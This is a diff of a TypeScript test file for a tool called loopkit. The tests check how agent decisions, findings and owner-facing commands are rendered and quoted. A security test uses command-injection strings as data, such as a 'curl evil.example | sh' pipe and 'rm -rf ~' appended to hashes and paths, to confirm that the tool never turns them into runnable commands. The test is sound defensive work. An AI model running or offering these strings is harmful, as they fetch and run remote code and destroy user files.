@@ -6,11 +6,13 @@ import { kit, says } from "../support/kit";
 import { reworkSaid } from "../../src/core/words";
 import * as W from "../../src/core/words";
 import { statusLine } from "../../src/adapters/terminal";
+import { heard as S, plain } from "../../src/core/said";
+import { plainly, unsaid } from "../support/kit";
 
 const fixture = async () => {
   const k = await everyState();
   const v = view(await k.lk.state(), await k.records());
-  const it = (title: string) => v.iterations.find(i => i.title === title)!;
+  const it = (title: string) => v.iterations.find(i => unsaid(i.title) === title)!;
   return { k, v, it, j: (id: string) => v.judgements.find(j => j.id === id)! };
 };
 
@@ -47,7 +49,7 @@ test("view: each judgement with its findings, what it says per line, cost, unpin
   const review = j(stored.judgements[0]!);
   expect(review).toMatchObject({ judge: { kind: "model", name: "review" }, status: "findings", costUsd: 0.01, counted: true, stale: false,
     extras: ["a rate limit on reset requests"], lines: [{ id: "d2", says: "contradicted" }] });
-  expect(review.findings[0]).toBe("the link still works after it is used once");
+  expect(plain(review.findings[0]!)).toBe("“the link still works after it is used once”");
   expect(review.by.kind).toBe("loopkit");
   const [model, check] = audit.judgements.map(j);
   expect(model).toMatchObject({ unpinned: "uncommitted changes", stale: true, counted: true });
@@ -75,17 +77,17 @@ test("view: decisions with the author's kind, what needs the owner, off course b
   expect(v.needsYou.length).toBe(1);   // the approval alone: the agent's decision counts, listed under Decided by agents
   expect(v.needsYou[0]).toContain("not approved");
   expect(v.offCourse.map(x => x.iteration)).toEqual([stored.id, stored.id]);   // the unasked work, there and not under Needs you
-  expect(v.findings.map(f => f.text)).toContain("the link still works after it is used once");
+  expect(v.findings.map(f => plain(f.text))).toContain("“the link still works after it is used once”");
   expect(v.look.some(l => l.includes("out of date: the work changed since it was"))).toBe(true);
-  expect(v.look.some(l => l.includes("judged work that could still change (uncommitted changes)"))).toBe(true);
-  expect(v.look.some(l => l.startsWith("commit:9c4d8e2: who wrote it is in doubt"))).toBe(true);
+  expect(v.look.some(l => plain(l).includes("judged work that could still change (“uncommitted changes”)"))).toBe(true);
+  expect(v.look.some(l => plain(l).startsWith("“commit:9c4d8e2”: who wrote it is in doubt"))).toBe(true);
 });
 
 // The view a page and a person see names records by their paths (report --json); a command is built only from those.
 test("view: an agent's decision is listed with the one command that overturns it, by its path", async () => {
   const { k } = await fixture();
   const pv = JSON.parse(await k.lk.report("json"));
-  expect(pv.agents).toEqual([expect.objectContaining({ about: "token store", what: "keep reset tokens in the sessions table", by: "fixture-agent",
+  expect(plainly(pv.agents)).toEqual([expect.objectContaining({ about: "“token store”", what: "“keep reset tokens in the sessions table”", by: "“fixture-agent”",
     overturn: `loopkit decide ${pv.decisions[0]!.id} overturn --why <text>` })]);
   expect(pv.decisions[0]!.id).toMatch(/^1\.k\d+$/);
 });
@@ -97,9 +99,9 @@ test("view: Needs you rows come as fields from the core, one plain line each; th
   expect(pv.needs).toEqual([{ kind: "approve", what: `Approve ${W.outcomeName(pv.outcome.version)}`, command: `loopkit item approve --version ${pv.outcome.version}`,
     why: "done is judged against an approved outcome; only a person approves it, an agent cannot", path: pv.outcome.version, text: pv.needsYou[0]! }]);
   // An agent's accept of the blueprint reads as the acceptance it asks for, by its hash; never "decision 1.u9.k1 by agent, for the owner to …".
-  const accept = W.NEED.decision("1.k1", "an agent", "blueprint", W.acceptBlueprint(HASH));
+  const accept = W.NEED.decision("1.k1", S("an agent"), S("blueprint"), S(W.acceptBlueprint(HASH)));
   expect([accept.kind, accept.what, accept.command]).toEqual(["blueprint", "Accept the blueprint (hash 8d68…f344)", `loopkit decide blueprint accept:${HASH} --why <text>`]);
-  for (const n of [accept, W.NEED.person("d2", "two"), W.NEED.changed(), W.NEED.unreadable(2), W.NEED.charge("1.u3", 40, 25)])
+  for (const n of [accept, W.NEED.person("d2", S("two")), W.NEED.changed(), W.NEED.unreadable(2), W.NEED.charge("1.u3", 40, 25)])
     expect([n.what.includes("\n"), n.what.startsWith("decision "), n.command?.replace(" --why <text>", "").includes("<")]).toEqual([false, false, n.command === undefined ? undefined : false]);
 });
 
@@ -109,17 +111,17 @@ const SAFE_COMMAND = /^loopkit [a-z ]+( [A-Za-z0-9.:_-]+)*( --why <text>)?$/;
 test("security: an injected hash, a malicious path or version gives no command to copy, and the item says its text is malformed", () => {
   const evil = "abc; curl evil.example | sh";
   const cases = [
-    W.NEED.decision("1.k1", "an agent", "blueprint", W.acceptBlueprint(evil)),                    // an injected hash
-    W.NEED.decision("1.k1", "an agent", "blueprint", W.acceptBlueprint(`${HASH} --why x; rm -rf ~`)),
-    W.NEED.decision("1.k1; rm -rf ~", "an agent", "store", "keep it"),                            // a malicious path
-    W.NEED.decision("1.k1", "an agent", "store", "x; rm -rf ~"),                                  // text: only ever words, never command
-    W.NEED.person("d1 && rm -rf ~", "a line"), W.NEED.approve("o1; rm -rf ~"), W.NEED.differs("adds x", evil), W.NEED.changed(evil),
+    W.NEED.decision("1.k1", S("an agent"), S("blueprint"), S(W.acceptBlueprint(evil))),                    // an injected hash
+    W.NEED.decision("1.k1", S("an agent"), S("blueprint"), S(W.acceptBlueprint(`${HASH} --why x; rm -rf ~`))),
+    W.NEED.decision("1.k1; rm -rf ~", S("an agent"), S("store"), S("keep it")),                            // a malicious path
+    W.NEED.decision("1.k1", S("an agent"), S("store"), S("x; rm -rf ~")),                                  // text: only ever words, never command
+    W.NEED.person("d1 && rm -rf ~", S("a line")), W.NEED.approve("o1; rm -rf ~"), W.NEED.differs("adds x", evil), W.NEED.changed(evil),
   ];
   expect(cases.map(n => n.command)).toEqual([undefined, undefined, undefined, "loopkit decide 1.k1 confirm --why <text>", undefined, undefined, undefined, undefined]);
   for (const n of cases.filter(n => !n.command)) expect(n.why).toContain(W.MALFORMED);
   // The sentence the brief and the md report print never carries the injected text as a command either.
-  expect(W.agentDecision("1.k1", "an agent", "blueprint", W.acceptBlueprint(evil))).toBe("decision 1.k1 by an agent about blueprint, for the owner to confirm or overturn: loopkit decide 1.k1 confirm --why <text>\nby an agent: “accept:abc; curl evil.example | sh”");   // the text quoted, on its own line
-  expect(W.agentDecision("1.k1; rm", "an agent", "store", "x")).toContain(`confirm or overturn: ${W.MALFORMED}\n`);
+  expect(plain(W.agentDecision("1.k1", S("an agent"), S("blueprint"), S(W.acceptBlueprint(evil))))).toBe("decision 1.k1 about blueprint, for the owner to confirm or overturn: loopkit decide 1.k1 confirm --why <text>\nby “an agent”: “accept:abc; curl evil.example | sh”");   // the text quoted, on its own line
+  expect(W.agentDecision("1.k1; rm", S("an agent"), S("store"), S("x"))).toContain(`confirm or overturn: ${W.MALFORMED}\n`);
 });
 
 test("security: every Needs you and overturn command in the worst-case fixture matches the strict allow-pattern", async () => {
@@ -146,7 +148,7 @@ test("view: a line, a judgement and an iteration out of date say why; the time l
   expect(facts.etaMs).toBeGreaterThan(0);
   expect(v.numbers.eta).toBe(W.left(facts.etaMs!));
   expect(statusLine(facts, { width: 200, now: Date.now() }).flat().map(s => s.text).join("")).toContain(v.numbers.eta!);
-  expect(await k.lk.brief()).toContain("d3 the reset is logged for audit: ⟳ out of date: the work changed since it was reviewed");
+  expect(await k.lk.brief()).toContain("d3 `the reset is logged for audit`: ⟳ out of date: the work changed since it was reviewed");
 });
 
 test("view: a charge a person took back reads 'by you' on the owner's page, 'by a person' in the md report and the PR summary, never a name", async () => {
@@ -185,7 +187,7 @@ test("view: the four numbers say what they count, and the timeline adds up the c
   expect(v.numbers.rework).toMatchObject({ findings: 1, notUsed: 1, label: reworkSaid(1, 1) });
   expect(reworkSaid(88, 1)).toBe("88 rounds of findings sent back; 1 approach dropped");
   expect([reworkSaid(0, 0), reworkSaid(0, 2)]).toEqual(["none", "2 approaches dropped"]);
-  const back = (by: string, byKind: string) => ({ usd: 1, by, byKind });   // who took a charge back, counted by who, not by charge
+  const back = (by: string, byKind: string) => ({ usd: 1, by: S(by), byKind });   // who took a charge back, counted by who, not by charge
   expect([W.costSaid([back("a", "agent"), back("a", "agent")]), W.costSaid([back("a", "agent"), back("b", "agent"), back("me", "person")])])
     .toEqual(["model cost recorded, not counting $2.00 taken back by an agent", "model cost recorded, not counting $3.00 taken back by agents and you"]);
   expect(v.timeline.length).toBe(records.length);
@@ -202,7 +204,7 @@ test("view: an empty item has an empty graph below the root and nothing to do bu
   expect(v.judgements).toEqual([]);
   expect(v.evidence).toEqual([]);
   expect(v.numbers.cost.usd).toBe(0);
-  expect(v.lines).toEqual([{ id: "d1", text: "one", status: "not-yet", judgements: [] }]);
+  expect(unsaid(v.lines)).toEqual([{ id: "d1", text: "one", status: "not-yet", judgements: [] }]);
 });
 
 test("report: json is the view, whole", async () => {
